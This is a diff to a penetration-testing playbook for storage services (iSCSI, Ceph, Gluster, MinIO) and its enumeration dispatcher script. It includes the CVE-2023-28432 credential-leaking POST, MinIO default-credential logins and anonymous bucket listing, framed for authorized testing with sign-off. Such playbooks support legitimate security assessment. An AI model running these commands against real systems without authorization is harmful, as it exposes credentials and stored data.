@@ -1,16 +1,20 @@
 ---
 service: storage
 title: Storage Fabric / Object Store (iSCSI / Ceph / Gluster / MinIO)
-ports: 3260, 7480, 6789, 24007, 9000
+ports: 3260, 3300, 7480, 6789, 24007, 9000, 9001
 aliases: iscsi, ceph, radosgw, gluster, minio
 ---
 
 # Storage fabric — quick wins
 
-**When you see it:** an iSCSI target (3260), Ceph RADOSGW (7480) / mon (6789), Gluster (24007),
-or MinIO (9000) endpoint — storage backends that expose block/object data. Unauth iSCSI lets
-you attach LUNs; MinIO has a config-disclosure CVE and default `minioadmin:minioadmin`. aranum
-does read-side discovery only — no mounts, downloads, or attaches.
+**When you see it:** an iSCSI target (3260), Ceph mon on msgr1 (6789) or **msgr2 (3300)**,
+Ceph RADOSGW (7480), MinIO on 9000 or its admin console 9001, or Gluster (24007) — storage
+backends that expose block/object data. Unauth iSCSI lets you attach LUNs; MinIO has a
+config-disclosure CVE and default `minioadmin:minioadmin`. aranum does **read-side discovery
+only** — no mounts, downloads, or attaches — and for the three HTTP ports (7480/9000/9001) it
+probes **both** HTTP and HTTPS and tests **both** MinIO and RADOSGW markers on each port.
+Carry the reported scheme+port forward into follow-ups rather than assuming an HTTP/9000
+mapping.
 
 > Authorized testing only. Triage is read-only. Attaching an iSCSI LUN, downloading objects,
 > or mounting a volume (marked ✏️) touches live data — get sign-off; attaching a LUN in use can
@@ -19,10 +23,20 @@ does read-side discovery only — no mounts, downloads, or attaches.
 ## Triage (read-only)
 ```sh
 nmap -sV -p 3260 --script iscsi-info H              # iSCSI targets + auth requirement
+nc -nv -w 4 H 3300                                   # Ceph msgr2 (v2 wire) reachable
+nc -nv -w 4 H 6789                                   # Ceph msgr1 (legacy) reachable
 curl -s http://H:7480/                              # RADOSGW (S3/Swift) — anonymous root
-curl -s http://H:9000/minio/health/live             # MinIO liveness
+curl -s http://H:9000/minio/health/live             # MinIO liveness (data port)
+curl -s http://H:9001/minio/health/live             # MinIO console / admin API
 nc -nv -w 4 H 24007                                  # Gluster daemon reachable
 ```
+
+> Review the dispatcher's per-IP output directory before pivoting: it saves
+> `ceph_mon_<port>.txt`, `minio_<scheme>_<port>.{headers,body}`,
+> `ceph_rgw_<scheme>_<port>.{headers,body}`, `iscsi_3260.txt`, and
+> `gluster_24007.txt`. The `.headers` / `.body` pair is the evidence base for
+> product confirmation — a `hit` line alone is a candidate, not a product
+> identification.
 
 ## Quick wins
 
@@ -39,22 +53,52 @@ unauth target can be logged into and appears as a local block device — full re
 
 ### MinIO — config disclosure & default creds ✏️
 ```sh
-# CVE-2023-28432: unauth POST leaks env vars incl MINIO_ROOT_USER/PASSWORD
-curl -s -X POST "http://H:9000/minio/bootstrap/v1/verify"
-# default creds:
-mc alias set t http://H:9000 minioadmin minioadmin && mc ls t
+# Use the scheme and port the dispatcher reported (http vs https; 9000 vs 9001):
+BASE="<scheme>://H:<port>"
+
+# Confirm product first — look for MinIO/x-minio in the saved artifact:
+grep -iE '(MinIO|x-minio)' \
+    /path/to/out/H/minio_${scheme}_${port}.{headers,body}
+
+# Determine version from the server header or /minio/admin/v3/info before testing CVE:
+curl -ks -D - "$BASE/" -o /dev/null | grep -iE '^server:'
+
+# CVE-2023-28432 (fixed in RELEASE.2023-03-20T20-16-18Z): unauth POST leaks env
+# vars incl MINIO_ROOT_USER/PASSWORD — send only after confirming product + version band.
+curl -ks -X POST "$BASE/minio/bootstrap/v1/verify"
+
+# Default creds (console port 9001 is the web/admin UI; 9000 is the data/S3 API):
+mc alias set t "$BASE" minioadmin minioadmin && mc ls t
 ```
 *Why:* CVE-2023-28432 returns the server's environment — including the root access/secret keys
 — to an unauthenticated request; `minioadmin:minioadmin` is the install default. Either yields
-full object-store access.
+full object-store access. **Validate MinIO identity from the dispatcher's saved
+`minio_*.headers` / `minio_*.body` before sending the bootstrap POST** — the dispatcher
+reports any HTTP 200 from `/minio/health/live` as a candidate, so 9001-but-not-MinIO
+dashboards and health-proxying reverse-proxies look the same as a live MinIO until you read
+the response bytes.
 
 ### RADOSGW / Ceph anonymous buckets
 ```sh
-curl -s http://H:7480/                              # S3 ListAllMyBuckets if anon-readable
-curl -s http://H:7480/BUCKET/                       # public bucket listing
+BASE="<scheme>://H:<port>"   # scheme and port from the dispatcher hit (7480/9000/9001)
+curl -ks "$BASE/"                              # S3 ListAllMyBuckets if anon-readable
+curl -ks "$BASE/BUCKET/"                       # public bucket listing
 ```
 *Why:* Ceph RADOSGW speaks the S3 API; misconfigured buckets with public ACLs list and serve
-objects to anonymous requests — the object-store equivalent of an open S3 bucket.
+objects to anonymous requests — the object-store equivalent of an open S3 bucket. The
+dispatcher checks `x-amz-request-id` / `x-rgw-object-type` / `ceph` / `radosgw` markers in
+response headers and body on each of 7480/9000/9001 over both HTTP and HTTPS — don't assume
+7480 is the only RADOSGW surface.
+
+### Ceph monitor — msgr1 / msgr2 segmentation finding
+```sh
+nc -nv -w 4 H 3300          # Ceph messenger v2 (default since Nautilus 14.2)
+nc -nv -w 4 H 6789          # Ceph messenger v1 (legacy, still common)
+```
+*Why:* The dispatcher reports raw TCP reachability on 3300 or 6789 as a storage finding; the
+Ceph messenger speaks neither HTTP nor a text banner, so `connected/open` from `nc` is the
+signal. Reachability of either monitor port from a user VLAN is typically a segmentation
+finding on its own — do not try to speak the messenger protocol directly.
 
 ### Gluster volume info
 ```sh
@@ -64,13 +108,44 @@ gluster --remote-host=H volume info all             # if management is reachable
 data and which nodes to target next.
 
 ## aranum helpers
-- `aranumtoolkit/network/enum-storage.sh` — dispatcher (iSCSI 3260 `iscsi-info`, Ceph/RADOSGW, Gluster, MinIO health; read-side discovery only — no mounts/downloads/attaches).
+- `aranumtoolkit/network/enum-storage.sh` — per-target port-switched probe. Routes:
+  - **3260 →** `nmap --script iscsi-info` (requires `nmap`; saved as
+    `iscsi_3260.txt`; grep for `iscsi-info:` / `Target Name:` to confirm).
+  - **3300, 6789 →** `nc -nv -w 4` reachability check (requires `nc`; saved
+    as `ceph_mon_<port>.txt`; grep for `connected`/`open`).
+  - **7480, 9000, 9001 →** HTTP+HTTPS loop (requires `curl`). For each
+    `(scheme, port)` pair the dispatcher issues two requests: `GET
+    /minio/health/live` (MinIO) and `GET /` (RADOSGW). It saves `.headers` and
+    `.body` per probe, and reports MinIO on any HTTP 200 **or** a `MinIO` /
+    `x-minio` marker match, and RADOSGW on `x-amz-request-id` /
+    `x-rgw-object-type` / `ceph` / `radosgw` markers.
+  - **24007 →** `nc -nv -w 4` reachability (requires `nc`; grep for
+    `gluster`/`connected`/`open`).
+  - Any other port routes to `log "storage: unsupported port …"` — the
+    dispatcher does nothing with it.
+
+  The dispatcher has **no write side** (no iSCSI login, no MinIO disclosure
+  POST, no bucket read, no mount). CVE-2023-28432 and default-cred checks
+  belong to the operator; `_hints.txt` lists the follow-ups aranum does not
+  automate.
 
 ## Gotchas
 - Attaching an iSCSI LUN that's actively mounted by a host can corrupt the filesystem — enumerate with `iscsi-info` and stop there unless sign-off covers attach.
-- MinIO 9000 collides with Portainer and others — require the `minio/health` marker before trusting the hit.
-- Ceph mon (6789) speaks the Ceph messenger protocol, not HTTP — RADOSGW (7480/80) is the S3 face for object access.
-- MinIO patched CVE-2023-28432 in RELEASE.2023-03-20 — version-gate; but default creds persist regardless of version.
+- MinIO 9000 collides with Portainer, 9001 collides with internal dashboards — a bare HTTP
+  200 from `/minio/health/live` is treated as a MinIO candidate by the dispatcher **without
+  any `MinIO`/`x-minio` header match**, so confirm the product from the saved
+  `.headers` / `.body` before pivoting.
+- The dispatcher probes both HTTP and HTTPS on 7480/9000/9001 — a product reported on the
+  HTTPS leg does not imply the HTTP leg is also live, and vice versa; the scheme and port in
+  each `hit` line are authoritative for follow-up.
+- Ceph mon (6789 msgr1, 3300 msgr2) speaks the Ceph messenger protocol, not HTTP — RADOSGW is the HTTP face for object access on 7480 / sometimes 9000 / 9001.
+- Reachability-only Ceph mon findings (nc `connected`/`open`) do not prove the monitor is
+  usable — they prove the port is open and typically document a segmentation issue.
+- MinIO patched CVE-2023-28432 in RELEASE.2023-03-20T20-16-18Z — the dispatcher does not
+  pull the build, so version-gate manually from the `Server:` header or
+  `/minio/admin/v3/info` before sending the disclosure POST. Default creds persist regardless of version.
+- `host` and `nc` are listed in the capabilities block but the dispatcher never invokes
+  `host`; `nc` is only used on 3300/6789 (Ceph mon) and 24007 (Gluster).
 
 ## Sources
 - CVE-2023-28432 (MinIO) advisory; nmap `iscsi-info` NSE; Ceph RADOSGW S3 docs; HackTricks `3260-pentesting-iscsi` / MinIO notes; aranum `enum-storage.sh`.
